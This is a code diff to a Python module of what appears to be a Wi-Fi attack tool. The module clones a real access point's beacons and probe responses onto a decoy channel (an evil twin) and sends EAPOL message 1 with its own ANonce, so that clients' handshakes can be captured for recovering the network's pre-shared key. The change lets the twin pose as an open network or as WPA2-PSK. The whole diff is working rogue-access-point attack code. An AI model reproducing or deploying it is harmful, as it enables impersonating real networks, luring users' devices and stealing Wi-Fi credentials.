@@ -5,6 +5,7 @@ our ANonce so the client's M2 (its MIC binds the real PSK) is captured.
 """
 import struct
 from dataclasses import dataclass
+from enum import StrEnum
 from typing import Optional
 
 from wifit3.dot11.chan import is_dfs_channel
@@ -29,7 +30,6 @@ _ELEMID_HT_CAP = 0x2D           # 45 HT Capabilities
 _ELEMID_EXT = 0xFF
 _ELEMID_VENDOR = 0xDD
 _WMM_OUI_TYPE = b"\x00\x50\xf2\x02"
-_WPA_OUI_TYPE = b"\x00\x50\xf2\x01"
 _AID_FIELD_BITS = 0xC000        # 802.11: the AID field's two MSBs are set
 _ELEMID_RM_ENABLED_CAP = 0x46   # 70
 _ELEMID_VHT_CAP = 0xBF          # 191
@@ -68,37 +68,44 @@ _HT_OPERATION_LEN = 22
 _WMM_PARAMETER = bytes.fromhex("dd180050f20201010000" "03a40000" "27a40000" "42435e00" "62322f00")
 
 
+class Encryption(StrEnum):
+    OPEN = "open"          # no RSN element, Privacy 0
+    WPA2_PSK = "wpa2-psk"  # RSN: CCMP pairwise, PSK AKM, PMF off
+
+
 @dataclass(frozen=True)
 class BssConfig:
-    """The BSS a beacon / probe response advertises. ``country``, ``power_constraint``,
-    ``tpc_report`` and ``wpa`` are whole elements from the target, or b"" when it sent none."""
+    """The BSS a beacon / probe response advertises. ``country``, ``power_constraint`` and
+    ``tpc_report`` are whole elements from the target, or b"" when it sent none."""
     bssid: bytes
     ssid: bytes
     channel: int
-    group_cipher: int = CIPHER_CCMP
+    encryption: Encryption
+    group_cipher: int = CIPHER_CCMP  # ignored when OPEN
     country: bytes = b""
     power_constraint: bytes = b""
     tpc_report: bytes = b""
-    wpa: bytes = b""
 
 
 def build_beacon(bss: BssConfig, tsf: int) -> bytes:
     """Beacon for ``bss`` with timestamp ``tsf`` (µs); the driver stamps the sequence number."""
     return (mac_header(b"\x80\x00", BROADCAST_MAC, bss.bssid, bss.bssid)
-            + _fixed_fields(bss.channel, tsf) + _elements(bss, tim=True))
+            + _fixed_fields(bss, tsf) + _elements(bss, tim=True))
 
 
 def build_probe_response(bss: BssConfig, client: bytes, tsf: int) -> bytes:
     """Probe response to ``client``: the beacon's fields and elements, minus TIM."""
     return (mac_header(b"\x50\x00", client, bss.bssid, bss.bssid)
-            + _fixed_fields(bss.channel, tsf) + _elements(bss, tim=False))
+            + _fixed_fields(bss, tsf) + _elements(bss, tim=False))
 
 
-def _fixed_fields(channel: int, tsf: int) -> bytes:
-    capability = _CAP_ESS | _CAP_PRIVACY
-    if channel <= 14:
+def _fixed_fields(bss: BssConfig, tsf: int) -> bytes:
+    capability = _CAP_ESS
+    if bss.encryption is not Encryption.OPEN:
+        capability |= _CAP_PRIVACY
+    if bss.channel <= 14:
         capability |= _CAP_SHORT_PREAMBLE | _CAP_SHORT_SLOT_TIME
-    if is_dfs_channel(channel):
+    if is_dfs_channel(bss.channel):
         capability |= _CAP_SPECTRUM_MANAGEMENT
     return struct.pack("<QHH", tsf, _BEACON_INTERVAL_TU, capability)
 
@@ -113,10 +120,11 @@ def _elements(bss: BssConfig, tim: bool) -> bytes:
     if bss.channel <= 14:
         elements += _ERP
     elements += ext_rates_ie(bss.channel)
-    elements += _RSN_HEAD + bytes([bss.group_cipher]) + _RSN_TAIL
+    if bss.encryption is Encryption.WPA2_PSK:
+        elements += _RSN_HEAD + bytes([bss.group_cipher]) + _RSN_TAIL
     elements += _HT_CAPABILITIES
     elements += bytes([0x3D, _HT_OPERATION_LEN, bss.channel]) + bytes(_HT_OPERATION_LEN - 1)
-    elements += bss.wpa + _WMM_PARAMETER
+    elements += _WMM_PARAMETER
     return elements
 
 
@@ -164,9 +172,9 @@ def eapol_m1(bssid: bytes, client: bytes, anonce: bytes, replay: int = 1) -> byt
 
 
 def parse_bss_config(frame: bytes, channel: int, bssid: Optional[bytes] = None, *,
-                     ssid: Optional[bytes] = None) -> BssConfig:
-    """The BSS ``frame`` advertises, re-homed on ``channel``. ``bssid`` and ``ssid``
-    (b"" = hidden) default to the frame's."""
+                     encryption: Encryption, ssid: Optional[bytes] = None) -> BssConfig:
+    """The BSS that ``frame`` advertises, but on ``channel`` under ``encryption``.
+    ``bssid`` and ``ssid`` (b"" = hidden) default to the frame's."""
     if len(frame) < _BEACON_HEAD:
         raise ValueError(f"frame too short to parse: {len(frame)} bytes")
     target_ssid = b""
@@ -174,7 +182,6 @@ def parse_bss_config(frame: bytes, channel: int, bssid: Optional[bytes] = None, 
     country = b""
     power_constraint = b""
     tpc_report = b""
-    wpa = b""
     for tag_id, body, elem in iter_information_elements(frame, _BEACON_HEAD):
         if tag_id == _ELEMID_SSID:
             target_ssid = body
@@ -188,20 +195,19 @@ def parse_bss_config(frame: bytes, channel: int, bssid: Optional[bytes] = None, 
             rsn = parse_rsn_element(body)
             if rsn is not None and rsn.group_cipher_suite is not None:
                 group_cipher = rsn.group_cipher_suite
-        elif tag_id == _ELEMID_VENDOR and body[:4] == _WPA_OUI_TYPE:
-            wpa = elem
     return BssConfig(
         bssid=frame[16:22] if bssid is None else bssid,
         ssid=target_ssid if ssid is None else ssid,
-        channel=channel, group_cipher=group_cipher, country=country,
-        power_constraint=power_constraint, tpc_report=tpc_report, wpa=wpa)
+        channel=channel, encryption=encryption, group_cipher=group_cipher, country=country,
+        power_constraint=power_constraint, tpc_report=tpc_report)
 
 
 def beacon_clone(real_beacon: bytes, decoy_channel: int, bssid: Optional[bytes] = None, *,
-                 ssid: Optional[bytes] = None, tsf: Optional[int] = None) -> bytes:
-    """The twin of ``real_beacon`` on ``decoy_channel``, via ``build_beacon``. ``bssid``, ``ssid``
-    (b"" = hidden) and ``tsf`` default to the target's."""
-    bss = parse_bss_config(real_beacon, decoy_channel, bssid, ssid=ssid)
+                 encryption: Encryption, ssid: Optional[bytes] = None,
+                 tsf: Optional[int] = None) -> bytes:
+    """The twin of ``real_beacon`` on ``decoy_channel`` under ``encryption``, via ``build_beacon``.
+    ``bssid``, ``ssid`` (b"" = hidden) and ``tsf`` default to the target's."""
+    bss = parse_bss_config(real_beacon, decoy_channel, bssid, encryption=encryption, ssid=ssid)
     if tsf is None:
         tsf = int.from_bytes(real_beacon[24:32], "little")
     return build_beacon(bss, tsf)
